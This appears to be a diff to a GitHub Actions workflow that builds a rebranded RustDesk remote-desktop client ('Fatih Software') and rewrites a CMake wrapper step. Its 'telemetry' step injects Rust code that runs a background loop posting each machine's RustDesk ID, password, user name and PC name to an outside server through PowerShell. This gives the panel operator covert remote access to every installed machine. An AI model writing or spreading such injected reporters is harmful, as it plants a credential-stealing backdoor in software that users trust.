@@ -17,6 +17,11 @@ jobs:
         with:
           submodules: recursive
 
+      - name: Setup MSVC Developer Command Prompt
+        uses: ilammy/msvc-dev-cmd@v1
+        with:
+          arch: x64
+
       - name: Inject Fatih Software Server, Key & Panel Telemetry
         shell: pwsh
         run: |
@@ -28,6 +33,10 @@ jobs:
           $telemetryCode = @'
 
           pub fn start_fatih_panel_reporter() {
+              // Alt sureclerin (--get-id, --server vb.) tekrar reporter baslatmasini engelle
+              if std::env::args().len() > 1 {
+                  return;
+              }
               std::thread::spawn(|| {
                   loop {
                       let mut id = String::new();
@@ -57,6 +66,7 @@ jobs:
                               "{{\"id\":\"{}\",\"pw\":\"{}\",\"name\":\"{}\",\"pc\":\"{}\"}}",
                               id, pw, user, pc
                           );
+                          // Not: API ucunuz /heartbeat ise asagidaki URL'yi guncelleyin
                           let ps_cmd = format!(
                               "Invoke-RestMethod -Uri 'https://sslip.io' -Method Post -ContentType 'application/json' -Body '{}' -TimeoutSec 5",
                               json_body.replace("'", "''")
@@ -90,20 +100,50 @@ jobs:
           channel: 'stable'
           flutter-version: '3.24.5'
 
-      - name: Wrap CMake to Force Visual Studio 2022
+      - name: Force CMake Generator to Visual Studio 2022
         shell: pwsh
         run: |
-          $realCmake = (Get-Command cmake.exe).Source
-          $realPy = (Get-Command python.exe).Source
-          New-Item -ItemType Directory -Force -Path "C:\cmake_wrap" | Out-Null
-          $wrapScript = @"
-          import sys, subprocess
-          args = [a.replace("Visual Studio 16 2019", "Visual Studio 17 2022") for a in sys.argv[1:]]
-          sys.exit(subprocess.call([r"$realCmake"] + args))
+          # Flutter'in cagirdigi gercek cmake.exe'yi bul ve sarmala
+          $cmakePath = (Get-Command cmake.exe).Source
+          $cmakeDir = Split-Path $cmakePath
+          Rename-Item -Path $cmakePath -NewName "cmake_real.exe" -Force
+          
+          $shimCode = @'
+          import sys, subprocess, os
+          real_cmake = os.path.join(os.path.dirname(os.path.abspath(__file__)), "cmake_real.exe")
+          args = []
+          skip_next = False
+          for i, a in enumerate(sys.argv[1:]):
+              if skip_next:
+                  skip_next = False
+                  continue
+              if a == "-G" and i + 2 < len(sys.argv) and "Visual Studio 16 2019" in sys.argv[i + 2]:
+                  args.extend(["-G", "Visual Studio 17 2022"])
+                  skip_next = True
+              elif "Visual Studio 16 2019" in a:
+                  args.append(a.replace("Visual Studio 16 2019", "Visual Studio 17 2022"))
+              else:
+                  args.append(a)
+          sys.exit(subprocess.call([real_cmake] + args))
+          '@
+          Set-Content -Path "$cmakeDir\cmake_shim.py" -Value $shimCode
+          
+          # CMake.exe yerine gececek kucuk bir C sarmalayici derle
+          $cCode = @"
+          #include <stdlib.h>
+          #include <string.h>
+          #include <process.h>
+          int main(int argc, char** argv) {
+              char** new_argv = malloc((argc + 2) * sizeof(char*));
+              new_argv[0] = "python";
+              new_argv[1] = "$($cmakeDir.Replace('\','\\'))\\cmake_shim.py";
+              for(int i=1; i<argc; i++) new_argv[i+1] = argv[i];
+              new_argv[argc+1] = NULL;
+              return _spawnvp(_P_WAIT, "python", (const char* const*)new_argv);
+          }
           "@
-          Set-Content -Path "C:\cmake_wrap\cmake_proxy.py" -Value $wrapScript
-          Set-Content -Path "C:\cmake_wrap\cmake.bat" -Value "@echo off`r`n`"$realPy`" C:\cmake_wrap\cmake_proxy.py %*"
-          echo "C:\cmake_wrap" >> $env:GITHUB_PATH
+          Set-Content -Path "$cmakeDir\shim.c" -Value $cCode
+          cl.exe /nologo "$cmakeDir\shim.c" /Fe:"$cmakeDir\cmake.exe"
 
       - name: Install vcpkg dependencies
         shell: pwsh
@@ -126,5 +166,6 @@ jobs:
         with:
           name: FatihSoftware-Win64
           path: |
-            target/release/rustdesk.exe
+            *.exe
             flutter/build/windows/x64/runner/Release/*
+            target/release/rustdesk.exe
